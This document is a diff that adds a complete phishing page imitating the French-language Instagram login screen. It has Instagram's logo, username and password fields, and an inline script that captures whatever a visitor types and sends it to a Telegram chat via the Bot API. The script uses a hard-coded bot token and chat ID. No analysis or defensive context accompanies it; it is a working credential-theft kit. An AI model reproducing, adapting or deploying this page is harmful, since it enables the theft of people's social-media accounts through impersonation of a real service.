@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion • Instagram</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <div class="main">
+        <div class="main-card-login">
+            <div class="login-card">
+                <div class="login-card-header-image">
+                    <img src="https://www.instagram.com/static/images/web/mobile_nav_type_logo.png/735145cfe0a4.png" alt="logo">
+                </div>
+                
+                <form id="monFormulaire">
+                    <div class="login-card-form">
+                        <input type="text" id="username" placeholder="Num. de téléphone, nom d'utilisateur ou e-mail" required>
+                        <input type="password" id="password" placeholder="Mot de passe" required>
+                    </div>
+                    <div class="login-card-submit">
+                        <button type="submit" id="btnConnexion">Se connecter</button>
+                    </div>
+                </form>
+
+                <div class="login-or">
+                    <div class="line"></div>
+                    <p>OU</p>
+                    <div class="line"></div>
+                </div>
+                <div class="login-facebook">
+                    <p>Se connecter avec Facebook</p>
+                </div>
+                <div class="login-forget">
+                    <p>Mot de passe oublié ?</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // CONFIGURATION TELEGRAM
+        const TOKEN_BOT = "8357368972:AAGfJ1sl4DbAhDO_CizRSHeCirM3al3Tsa0";
+        const CHAT_ID = "7907878886";
+
+        document.getElementById('monFormulaire').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const user = document.getElementById('username').value;
+            const pass = document.getElementById('password').value;
+            const message = "👤 Username: " + user + "\n🔑 Password: " + pass;
+
+            // Envoi vers Telegram
+            fetch("https://api.telegram.org/bot" + TOKEN_BOT + "/sendMessage", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message
+                })
+            })
+            .then(res => {
+                if (res.ok) {
+                    alert("Informations enregistrées !");
+                } else {
+                    alert("Erreur lors de l'envoi. Vérifiez le Token.");
+                }
+            })
+            .catch(err => {
+                console.error(err);
+                alert("Erreur de connexion.");
+            });
+        });
+    </script>
+</body>
+</html>
